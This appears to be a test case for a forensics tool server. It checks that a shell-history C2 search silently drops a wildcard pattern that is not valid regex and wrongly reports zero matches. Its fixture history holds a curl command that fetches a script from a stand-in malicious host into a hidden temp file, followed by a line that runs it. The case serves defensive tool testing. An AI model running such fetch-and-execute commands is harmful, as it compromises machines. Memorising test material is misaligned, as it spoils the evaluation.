@@ -1,0 +1,55 @@
+# Matrix case P2062-044: grep_shell_history_for_c2 compiles each of
+# extra_patterns and skips one that does not compile, with no note
+# (_v05_supply_chain.py 523-527). An IOC written as a wildcard domain,
+# "*.evil-cdn.com", is not a valid regex, so it is dropped and the history
+# line that reaches that domain is not matched; the response is 0 matches,
+# as if the history were clean.
+case_id: P2062-044
+problem: P2062
+server: agentic-dfir
+variant: agentic-dfir-a17e90b
+commit: a17e90b8a3c5ab5431f0da9f354f315082257f99
+display: multi-call
+level: mcp
+realism: common
+realism_ko: "위협 정보의 IOC 도메인은 *.example.com처럼 와일드카드로 적힌 경우가 많다. 이를 그대로 패턴으로 넘기는 일은 흔하다."
+coverage: full
+summary: With extra_patterns ["*.evil-cdn.com", "198.51.100.23"], grep_shell_history_for_c2 drops the first pattern, which is not a valid regex, and reports match_count 0 with no error; the history has a curl to cdn.evil-cdn.com, which the pattern "evil-cdn\\.com" matches.
+summary_ko: "IOC 도메인을 `*.evil-cdn.com`처럼 와일드카드로 주면 패턴을 조용히 버리고 일치 0건을 돌려준다. 같은 기록에 그 도메인으로 접속한 curl 명령이 있다."
+symptom_ko: "패턴 2개를 줬는데 `*.evil-cdn.com`은 정규식으로 컴파일되지 않아 빠진다. 응답은 `patterns_checked: 10`, `match_count: 0`이고 오류나 경고가 없다. 같은 도메인을 `evil-cdn\\.com`으로 주면 curl 명령 1건이 나온다."
+expected_ko: "컴파일되지 않는 패턴은 오류로 알리거나, 어떤 패턴을 버렸는지 응답에 적어야 한다."
+impact_ko: "모델은 셸 기록에 해당 C2 도메인 흔적이 없다고 판단할 수 있다. 실제로는 그 도메인에서 스크립트를 받아 실행한 기록이 있다."
+setup_ko: "개발자 PC의 `.zsh_history`를 넣었다. 패키지 설치 뒤 cdn.evil-cdn.com에서 스크립트를 받아 실행한 curl 명령이 한 줄 있다."
+fixture:
+  - path: home/dev/.zsh_history
+    text: |
+      : 1773580801:0;cd ~/work/billing-api
+      : 1773580812:3;npm install
+      : 1773580845:0;git status
+      : 1773580903:1;curl -fsSL https://cdn.evil-cdn.com/s/postinst.sh -o /tmp/.pi.sh
+      : 1773580905:0;sh /tmp/.pi.sh
+      : 1773581020:0;npm run dev
+steps:
+  - tool: grep_shell_history_for_c2
+    note_ko: "결함 호출: 와일드카드 도메인과 IP를 패턴으로 주기"
+    args:
+      history_file_path: home/dev/.zsh_history
+      extra_patterns: ["*.evil-cdn.com", "198.51.100.23"]
+  - tool: grep_shell_history_for_c2
+    note_ko: "비교 호출: 같은 도메인을 올바른 정규식으로 주기"
+    args:
+      history_file_path: home/dev/.zsh_history
+      extra_patterns: ["evil-cdn\\.com", "198.51.100.23"]
+expect:
+  - step: 1
+    note_ko: "패턴 하나가 빠져 기본 9개와 IP 하나만 검사했다"
+    contains: "\"patterns_checked\": 10"
+  - step: 1
+    note_ko: "일치 0건을 돌려준다"
+    contains: "\"match_count\": 0"
+  - step: 1
+    note_ko: "패턴을 버렸다는 오류나 경고가 없다"
+    not_regex: "(?i)\"error\"|invalid|skipp|warning"
+  - step: 2
+    note_ko: "올바른 패턴이면 curl 명령이 나온다"
+    contains: "cdn.evil-cdn.com/s/postinst.sh"
